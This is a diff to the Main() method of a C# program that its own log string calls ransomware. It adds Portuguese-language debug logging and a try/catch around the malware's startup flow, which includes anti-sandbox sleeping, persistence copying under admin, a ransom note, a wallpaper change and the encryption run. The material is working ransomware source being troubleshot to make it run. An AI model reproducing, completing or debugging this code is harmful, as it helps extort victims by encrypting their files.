@@ -63,25 +63,59 @@ namespace ConsoleApplication7
         private static extern Int32 SystemParametersInfo(UInt32 action, UInt32 uParam, String vParam, UInt32 winIni);
         static void Main(string[] args)
         {
-            //password = CreatePassword(40);
-            //passwordRsa = RSA_Encrypt(password, rsaKey());
-            //messages.Add("---RSA KEY---");
-            //messages.Add(passwordRsa);
-            //messages.Add("---RSA KEY---");
-            if (isOver())
+            // DEBUG: Criar log de inicialização
+            string logPath = "C:\\ransomware_debug.log";
+            System.IO.File.WriteAllText(logPath, $"=== RANSOMWARE DEBUG ===\n");
+            System.IO.File.AppendAllText(logPath, $"Iniciado em: {DateTime.Now}\n");
+            System.IO.File.AppendAllText(logPath, $"Executavel: {System.Reflection.Assembly.GetExecutingAssembly().Location}\n");
+            System.IO.File.AppendAllText(logPath, $"AppData: {Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData)}\n\n");
+            
+            try
             {
-                new System.Threading.Thread(() => { Run(); }).Start();
-                return;
-            }
-            if (AlreadyRunning())
-            {
-                System.Environment.Exit(1);
-            }
-            if (checkSleep)
-            {
-                sleepOutOfTempFolder();
-                //System.Threading.Thread.Sleep(sleepTextbox * 1000);
-            }
+                //password = CreatePassword(40);
+                //passwordRsa = RSA_Encrypt(password, rsaKey());
+                //messages.Add("---RSA KEY---");
+                //messages.Add(passwordRsa);
+                //messages.Add("---RSA KEY---");
+                
+                // DEBUG: Desativado temporariamente para teste
+                System.IO.File.AppendAllText(logPath, "Verificando isOver()...\n");
+                bool over = isOver();
+                System.IO.File.AppendAllText(logPath, $"isOver() retornou: {over}\n");
+                
+                if (over)
+                {
+                    System.IO.File.AppendAllText(logPath, "isOver() = true, iniciando Run() em thread...\n");
+                    new System.Threading.Thread(() => { 
+                        try {
+                            System.IO.File.AppendAllText(logPath, "Thread Run() iniciada...\n");
+                            Run();
+                            System.IO.File.AppendAllText(logPath, "Thread Run() concluida\n");
+                        } catch (Exception ex) {
+                            System.IO.File.AppendAllText(logPath, $"ERRO na thread: {ex.Message}\n{ex.StackTrace}\n");
+                        }
+                    }).Start();
+                    System.IO.File.AppendAllText(logPath, "Main() saindo apos iniciar thread\n");
+                    return;
+                }
+                
+                System.IO.File.AppendAllText(logPath, "Verificando AlreadyRunning()...\n");
+                bool running = AlreadyRunning();
+                System.IO.File.AppendAllText(logPath, $"AlreadyRunning() retornou: {running}\n");
+                
+                if (running)
+                {
+                    System.IO.File.AppendAllText(logPath, "AlreadyRunning() = true, saindo...\n");
+                    System.Environment.Exit(1);
+                }
+                
+                System.IO.File.AppendAllText(logPath, "Executando codigo principal...\n");
+                
+                if (checkSleep)
+                {
+                    sleepOutOfTempFolder();
+                    //System.Threading.Thread.Sleep(sleepTextbox * 1000);
+                }
             if (checkAdminPrivilage)
             {
                 copyResistForAdmin(processName);
@@ -126,6 +160,13 @@ namespace ConsoleApplication7
             addAndOpenNote();
             SetWallpaper(base64Image);
             new System.Threading.Thread(() => { Run(); }).Start();
+            
+            }
+            catch (Exception ex)
+            {
+                System.IO.File.AppendAllText(logPath, $"ERRO FATAL: {ex.Message}\n{ex.StackTrace}\n");
+                throw;
+            }
         }
 
         public static void Run()
